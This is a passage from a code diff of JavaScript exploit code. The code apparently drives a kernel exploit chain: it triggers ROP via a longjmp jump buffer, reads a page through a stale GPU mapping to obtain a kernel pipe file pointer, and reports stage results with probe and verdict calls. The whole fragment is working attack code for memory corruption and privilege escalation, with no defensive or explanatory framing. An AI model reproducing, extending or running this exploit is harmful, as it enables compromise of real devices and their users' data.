+      const dst = p12fdPageVa(e.i) + e.s.sampleOff;
       stage_write64(stage_view, p12_src_off, val);
       p12_write_copy_cmd(p12_src_va, dst, 8);
       p12_frame(54, p12GcL, 0xC0108102, p12_sub_va, 0);
@@ -3210,7 +9094,7 @@ const p12fdOwnL = stage_view.getUint32(RESULT_OFF, true), p12fdOwnH = stage_view
 probePost('p12fd-sigio-set', `pid=0x${hex32(p12fdPid)}|sigFd=${p12fdSigFd}|ioctl_fiosetown=0x${hex32(p12fdOwnH)}${hex32(p12fdOwnL)}`);
 if (p12fdOwnL !== 0 || p12fdOwnH !== 0) { if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; } verdict('P12FD_SIGIO_FAIL|ioctl', 'fail'); return; }
 // Stage 2: GPU-read the active page from the stale mapping to obtain the pipe struct file*.
-p12_setup_gpu_copy(p12v_va + p12fdActive.i * 0x4000, 0x1000);
+p12_setup_gpu_copy(p12fdPageVa(p12fdActive.i), 0x1000);
 triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
 const p12fdGpL = stage_view.getUint32(RESULT_OFF, true), p12fdGpH = stage_view.getUint32(RESULT_OFF + 4, true);
 p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
